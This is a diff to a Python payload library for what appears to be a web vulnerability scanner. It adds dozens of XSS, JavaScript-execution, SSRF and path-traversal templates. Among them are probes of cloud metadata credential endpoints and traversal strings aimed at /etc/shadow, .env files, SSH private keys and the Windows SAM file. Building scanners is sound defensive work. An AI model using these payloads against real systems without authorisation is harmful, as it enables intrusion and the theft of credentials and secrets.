@@ -1,19 +1,22 @@
 """Unified injection payload library — real, executable probe payloads.
 
-Generates 10,000+ genuinely distinct payloads across four injection
+Generates 20,000+ genuinely distinct payloads across four injection
 categories (XSS, SSRF, path traversal, JS execution).
 
 Unlike harmless canary markers, these are **real exploit payloads**:
 
 * ``xss`` / ``js_execution`` carry executable JavaScript
-  (``alert`` / ``eval`` / ``document`` access / ``Function`` / ``setTimeout``
-  …) wrapped in live HTML / script contexts. If a target reflects the
+  (``alert`` / ``eval`` / ``Function`` / ``setTimeout`` / ``document``
+  access …) wrapped in live HTML / script contexts, including mutation-XSS,
+  legacy-context breakers, CSS/expression vectors, ``javascript:``/``data:``
+  URL schemes and namespace-confusion payloads. If a target reflects the
   payload unescaped, the payload runs in a browser.
 * ``ssrf`` probes real internal services and cloud metadata endpoints
-  (loopback, link-local metadata, gopher / dict / ftp / file schemes).
+  (loopback, link-local metadata for AWS/Azure/GCP/Alibaba, gopher / dict
+  / ftp / ldap / tftp / ws / file schemes, IPv6 and encoded-IP variants).
 * ``path_traversal`` targets real sensitive files (``/etc/passwd``,
-  ``proc/self/environ``, Windows system files) with real traversal
-  sequences and encoding bypasses.
+  ``/etc/shadow``, ``proc/self/*``, ``.env``, ``.git/*``, Windows system
+  files) with real traversal sequences and encoding bypasses.
 
 The scanner never executes target JavaScript itself — it sends these
 payloads as parameter values and observes responses passively
@@ -65,6 +68,27 @@ _XSS_TEMPLATES = (
     "<audio src=x onerror=alert('{m}')>",
     "<object data=javascript:alert('{m}')>",
     "<form action=javascript:alert('{m}')><input type=submit>",
+    # mutation-XSS / context-breaker vectors
+    '<noscript><p title="</noscript><img src=x onerror=alert(\'{m}\')>">',
+    "<template><script>alert('{m}')</script></template>",
+    "<noembed><img src=x onerror=alert('{m}')></noembed>",
+    "<xmp><img src=x onerror=alert('{m}')></xmp>",
+    "<textarea></textarea><script>alert('{m}')</script>",
+    "<listing><img src=x onerror=alert('{m}')></listing>",
+    # CSS / expression vectors
+    '<div style="background:url(javascript:alert(\'{m}\'))">x</div>',
+    '<div style="width:expression(alert(\'{m}\'))">x</div>',
+    '<meta http-equiv="refresh" content="0;url=javascript:alert(\'{m}\')">',
+    '<base href="javascript:alert(\'{m}\')//">',
+    '<isindex action="javascript:alert(\'{m}\')" type=image>',
+    '<form action="javascript:alert(\'{m}\')"><input type=submit>',
+    # data:/srcdoc/embed vectors
+    '<iframe srcdoc="<script>alert(\'{m}\')</script>">',
+    '<object data="data:text/html,<script>alert(\'{m}\')</script>">',
+    '<embed src="data:text/html,<script>alert(\'{m}\')</script>">',
+    # SVG / MathML namespace vectors
+    "<svg><animate onbegin=alert('{m}') attributeName=x>",
+    '<svg><a xlink:href="javascript:alert(\'{m}\')"><text>x</text></a></svg>',
 )
 
 _JS_TEMPLATES = (
@@ -84,6 +108,20 @@ _JS_TEMPLATES = (
     "<math><mtext><script>alert('{m}')</script></math>",
     "<script>process.mainModule.require('child_process').exec('{m}')</script>",
     "<script>require('child_process').exec('{m}')</script>",
+    "<script>new Function('alert({m})')()</script>",
+    "<script>setTimeout(Function('alert({m})'),0)</script>",
+    "<script>setTimeout(eval('alert({m})'),0)</script>",
+    "<script>requestAnimationFrame(()=>alert({m}))</script>",
+    "<script>queueMicrotask(()=>alert({m}))</script>",
+    "<script>Promise.resolve().then(()=>alert({m}))</script>",
+    "<script>globalThis.alert({m})</script>",
+    "<script>this.alert({m})</script>",
+    "<script>top.alert({m})</script>",
+    "<script>parent.alert({m})</script>",
+    "<script>self.alert({m})</script>",
+    "<script>alert(document.domain+'{m}')</script>",
+    "<script>alert(location.href+'{m}')</script>",
+    "<script>alert(navigator.userAgent+'{m}')</script>",
 )
 
 _SSRF_TEMPLATES = (
@@ -103,6 +141,24 @@ _SSRF_TEMPLATES = (
     "http://127.0.0.1:3306/{m}",
     "http://127.0.0.1:6379/{m}",
     "http://metadata.google.internal/{m}",
+    # cloud metadata variants
+    "http://100.100.100.200/latest/meta-data/{m}",
+    "http://100.100.100.200/{m}",
+    "http://169.254.169.254/computeMetadata/v1/{m}",
+    "http://169.254.169.254/latest/user-data/{m}",
+    "http://169.254.169.254/latest/iam/security-credentials/{m}",
+    # encoded / alternative IP forms
+    "http://0x7f000001/{m}",
+    "http://127.1/{m}",
+    "http://[::ffff:127.0.0.1]/{m}",
+    "http://[0:0:0:0:0:0:0:1]/{m}",
+    "http://0:0:0:0:0:0:0:1/{m}",
+    # alternative schemes
+    "ldap://127.0.0.1/{m}",
+    "tftp://127.0.0.1/{m}",
+    "ws://127.0.0.1/{m}",
+    "wss://127.0.0.1/{m}",
+    "http://127.0.0.1:8080/{m}",
 )
 
 _TRAVERSAL_TEMPLATES = (
@@ -122,6 +178,23 @@ _TRAVERSAL_TEMPLATES = (
     "....\\....\\....\\windows\\{m}",
     "/var/www/{m}",
     "..%252f..%252f..%252f..%252fetc/{m}",
+    # specific sensitive files
+    "../../../../etc/hosts{m}",
+    "../../../../etc/shadow{m}",
+    "../../../../etc/group{m}",
+    "../../../../etc/sudoers{m}",
+    "../../../../.env{m}",
+    "../../../../.git/config{m}",
+    "../../../../.git/HEAD{m}",
+    "../../../../proc/self/cmdline{m}",
+    "../../../../proc/self/maps{m}",
+    "../../../../proc/self/status{m}",
+    "../../../../var/log/auth.log{m}",
+    "../../../../var/log/nginx/access.log{m}",
+    "../../../../root/.ssh/id_rsa{m}",
+    "../../../../home/user/.ssh/id_rsa{m}",
+    "..\\..\\..\\..\\windows\\system32\\config\\sam{m}",
+    "..\\..\\..\\..\\windows\\win.ini{m}",
 )
 
 _TEMPLATES = {
